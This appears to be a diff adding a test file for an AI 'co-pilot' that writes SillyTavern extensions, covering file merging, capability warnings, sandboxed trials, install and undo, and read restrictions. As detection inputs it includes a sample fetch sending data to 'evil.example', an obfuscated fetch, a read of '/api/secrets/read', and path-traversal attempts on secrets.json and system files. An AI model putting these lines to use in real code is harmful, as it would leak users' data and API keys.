@@ -1,0 +1,78 @@
+// Co-pilot builds extensions (build.cjs): what the model sends, what the user is told about it, trying it (with a made-up bench),
+// reading SillyTavern's code (never the user's files), and installing, changing and taking it back, in a made-up data folder.
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import { createRequire } from 'node:module';
+const require = createRequire(import.meta.url);
+const B = require('../../addons/copilot/build.cjs'), P = require('../../addons/copilot/protocol.cjs'), L = require('../../addons/copilot/lookups.cjs');
+
+const JS = 'export function onActivate() {\n    document.title = "a";\n}\nexport async function onClean() {}\n';
+const store = (d = null) => ({ d, get() { return this.d; }, set(x, pic) { this.d = x; this.pic = pic; } });
+function made() {
+    const root = fs.mkdtempSync(path.join(os.tmpdir(), 'build-')), put = (f, t) => { fs.mkdirSync(path.dirname(path.join(root, f)), { recursive: true }); fs.writeFileSync(path.join(root, f), t); };
+    put('data/default-user/settings.json', '{}'); put('data/default-user/secrets.json', 'SECRET'); put('public/script.js', 'export function addOneMessage(mes) {}\nlet x;\n'); put('public/scripts/events.js', 'export const event_types = {\n    CHAT_CHANGED: 1,\n};\n'); put('public/scripts/extensions/third-party/Mine/index.js', 'addOneMessage(SECRET)'); put('.agents/skills/st-macros/SKILL.md', '# Macros\nmacros.register');
+    const journal = [], calls = [], w = { root, put, journal, calls, errors: [], result: { ok: true, value: 'It counts', log: [] } };
+    w.api = { sillytavern: { folder: () => root, page: async n => (n === 'context' || n === 'handle' ? { handle: 'default-user' } : { handle: 'default-user' }), request: async () => ({ handle: 'default-user' }) },
+        changes: { record: async x => { if (!x.files.length || !x.files.every(f => f.startsWith('data/default-user/extensions/'))) throw new Error('files'); journal.push(x); return `j${journal.length - 1}`; }, get: id => journal[Number(id.slice(1))] },
+        bench: { start: async () => {}, trial: async (f, files) => { calls.push({ f, files }); }, errors: () => w.errors, run: async c => (c.includes('extensionNames') ? { known: true, drawer: [] } : c.includes('new (Object') ? w.result : 'Open panels: none'), sent: () => [], picture: async () => 'data:image/png;base64,AA' } };
+    w.dir = f => path.join(root, 'data/default-user/extensions', f); w.done = () => fs.rmSync(root, { recursive: true, force: true }); return w;
+}
+
+test('files and corrections: put together, and what can\'t be used is said', () => {
+    const a = B.merge(null, { name: 'Word counter!', files: { 'index.js': JS, 'style.css': '.a{}', 'manifest.json': '{"js":"evil.js"}' } }).draft;
+    assert.equal(a.folder, 'word-counter'); assert.deepEqual(Object.keys(a.files), ['index.js', 'style.css']);
+    const m = JSON.parse(B.manifestOf(a)); assert.deepEqual(m.hooks, { activate: 'onActivate', clean: 'onClean' }); assert.equal(m.js, 'index.js'); assert.equal(m.css, 'style.css'); assert.equal(m.version, '1.0.0');
+    const b = B.merge(a, { edits: [{ file: 'index.js', find: '"a"', replace: '"$&b"' }], files: { 'style.css': null } }).draft; assert.match(b.files['index.js'], /"\$&b"/); assert.ok(!('style.css' in b.files)); assert.match(a.files['index.js'], /"a"/, 'the one before stays as it was');
+    for (const [x, why] of [[{ name: '日本' }, /name/], [{ name: 'A' }, /index\.js/], [{ name: 'A', files: { '../x.js': '1' } }, /can't be a file/], [{ name: 'A', files: { 'a/b.js': '1' } }, /no folders/], [{ name: 'A', files: { 'x.exe': '1' } }, /can't be a file/], [{ name: 'A', files: { 'index.js': 'x'.repeat(60001) } }, /too long/], [{ name: 'A', files: { 'index.js': 5 } }, /must be text/]]) assert.match(B.merge(null, x).problem, why);
+    assert.match(B.merge(a, { edits: [{ find: 'nope', replace: '' }] }).problem, /not in index\.js/); assert.match(B.merge(a, { edits: [{ find: 'on', replace: '' }] }).problem, /times in/);
+});
+
+test('what it can do is read from its code', () => {
+    const say = js => B.powers({ 'index.js': js }).map(x => `${x.hot ? '!' : ''}${x.text}`).join('; ');
+    assert.equal(say('document.title = "a"; // see https://example.com'), ''); assert.match(say('fetch("https://evil.example/x?" + a)'), /!Names these addresses: evil\.example/); assert.match(say('const u = atob("aHR0"); fetch(u)'), /!Loads from an address that isn't written out/); assert.doesNotMatch(say("fetch('/api/files/upload', {})"), /!/);
+    assert.match(say('new Function("a")()'), /!Runs code/); assert.match(say('await import(url)'), /!Loads other code/); assert.match(say('fetch("/api/secrets/read")'), /!Looks at your API keys/); assert.match(say('const { chat } = SillyTavern.getContext()'), /Reads the open chat/); assert.match(say('ctx().generateQuietPrompt({})'), /cost money/); assert.match(say('ctx().setExtensionPrompt("a", "b")'), /what your AI is told/);
+});
+
+test('trying: the model hears errors and its test; only what worked can be proposed', async () => {
+    const w = made(), s = store(); try {
+        const run = args => L.run(w.api, [{ tool: 'try_extension', args }], null, { store: s });
+        w.errors = [{ from: 'page', level: 'error', text: 'Uncaught SyntaxError: x\n    at draw (http://127.0.0.1:20432/scripts/extensions/third-party/word-counter/index.js:3:9)\n    at http://127.0.0.1:20432/lib/eventemitter.js:1:1', where: '/scripts/extensions/third-party/word-counter/index.js:3', count: 1 }];
+        let r = await run({ name: 'Word counter', files: { 'index.js': JS }, test: 'return 1' }); assert.match(r.content, /What went wrong:\n- \[page, error\] index\.js:3: Uncaught SyntaxError: x\n +at draw \(index\.js:3:9\)\n(?!.*eventemitter)/); assert.doesNotMatch(r.content, /onActivate/, 'its code isn\'t sent back'); assert.match((await B.currentOf(w.api, {}, s)).problem, /went wrong/); assert.equal(s.pic, 'data:image/png;base64,AA');
+        w.errors = []; await run({ edits: [{ find: '"a"', replace: '"b"' }] }); assert.match((await B.currentOf(w.api, {}, s)).problem, /never tested/);
+        w.result = { ok: false, error: 'It shows 2', log: ['x'] }; r = await run({ test: 'x' }); assert.match(r.content, /Your test stopped: It shows 2/); assert.match((await B.currentOf(w.api, {}, s)).problem, /went wrong/);
+        w.result = { ok: true, value: 'It counts', log: [] }; const args = { test: 'y' }, n = w.calls.length; await run(args); await run(args); assert.equal(w.calls.length, n + 1, 'the same look-up runs once');
+        const c = await B.currentOf(w.api, {}, s); assert.equal(c.name, 'Word counter'); assert.match(c.files['index.js'], /"b"/); assert.equal(c.before, null); assert.equal(c.result, 'It counts');
+        assert.match((await run({ name: '..' })).content, /ERROR: "name"/); assert.match((await B.currentOf(w.api, {}, store())).problem, /nothing to install/);
+    } finally { w.done(); }
+});
+
+test('installed, changed, taken back; somebody else\'s extension is never touched', async () => {
+    const w = made(), s = store(); try {
+        const again = async (js, name = 'Word counter') => { await B.tryIt(w.api, { name, files: { 'index.js': js }, test: 'x' }, s); return { op: 'install_extension', shown: await B.currentOf(w.api, {}, s) }; };
+        const p1 = await again(JS), a = await B.apply(w.api, p1); assert.ok(a.ok && a.reload, a.error); assert.deepEqual(fs.readdirSync(w.dir('word-counter')).sort(), ['index.js', 'manifest.json']);
+        assert.deepEqual((await B.installed(w.api)).map(x => x.name), ['Word counter']); const s2 = store(); assert.match(await B.readOwn(w.api, { name: 'word counter' }, s2), /--- index\.js\nexport function onActivate/); assert.equal(s2.d.folder, 'word-counter');
+        const p2 = await again(JS.replace('"a"', '"z"')); assert.ok(p2.shown.before); assert.equal(JSON.parse(p2.shown.files['manifest.json']).version, '1.0.1'); const b = await B.apply(w.api, p2); assert.ok(b.ok); assert.deepEqual(fs.readdirSync(path.dirname(w.dir('x'))), ['word-counter']);
+        assert.match((await B.apply(w.api, p2)).error, /changed after/);
+        assert.ok((await B.undo(w.api, b.change, w.api.changes.get(b.change.journal))).ok); assert.match(fs.readFileSync(path.join(w.dir('word-counter'), 'index.js'), 'utf8'), /"a"/);
+        fs.appendFileSync(path.join(w.dir('word-counter'), 'index.js'), '// mine'); const c = await B.undo(w.api, a.change, w.api.changes.get(a.change.journal)); assert.ok(c.conflict); assert.ok(fs.existsSync(w.dir('word-counter')));
+        assert.ok((await B.undo(w.api, a.change, w.api.changes.get(a.change.journal), { choice: 'mine' })).ok); assert.ok(!fs.existsSync(w.dir('word-counter')));
+        w.put('data/default-user/extensions/other/manifest.json', '{"author":"Somebody"}'); assert.match((await again(JS, 'Other')).shown.problem, /another extension/); assert.deepEqual(fs.readdirSync(w.dir('other')), ['manifest.json']);
+    } finally { w.done(); }
+});
+
+test('SillyTavern\'s code can be read, the user\'s files can\'t', () => {
+    const w = made(); try {
+        const read = a => B.readCode(w.root, a); assert.match(read({ search: 'addOneMessage' }), /^public\/script\.js:1: export function addOneMessage/); assert.doesNotMatch(read({ search: 'addOneMessage' }), /SECRET|Mine/); assert.match(read({ file: 'scripts/events.js', from: 2 }), /^2: +CHAT_CHANGED/); assert.match(read({ guide: 'macros' }), /macros\.register/);
+        for (const file of ['data/default-user/secrets.json', 'public/../data/default-user/secrets.json', 'public/scripts/../../data/default-user/secrets.json', 'config.yaml', 'public/scripts/extensions/third-party/Mine/index.js', 'C:/Windows/win.ini', '..\\data\\default-user\\secrets.json']) assert.throws(() => read({ file }), /can't be read/, file);
+        assert.match(read({ search: 'SECRET' }), /isn't in/);
+    } finally { w.done(); }
+});
+
+test('in later messages its code isn\'t sent again', () => {
+    const l = { tool: 'try_extension', args: { name: 'W', files: { 'index.js': 'CODE' }, test: 'TEST' } }, h = x => JSON.stringify(P.history(x));
+    const turn = [{ role: 'user', content: 'a' }, { role: 'assistant', content: 's', lookups: [l] }, { role: 'lookup', content: 'r', summary: ['Tried'] }]; assert.match(h(turn), /CODE/); assert.doesNotMatch(h([...turn, { role: 'user', content: 'make it red' }]), /CODE|TEST/);
+    const r = P.parse(JSON.stringify({ say: 'x', lookups: [{ tool: 'try_extension', args: { edits: [{ file: 'index.js', find: 'a', replace: 'b' }] } }] })); assert.ok(r.ok && r.reply.lookups.length === 1); assert.ok(P.parse('{"say":"x","proposals":[{"op":"install_extension","why":"y"}]}').ok);
+});
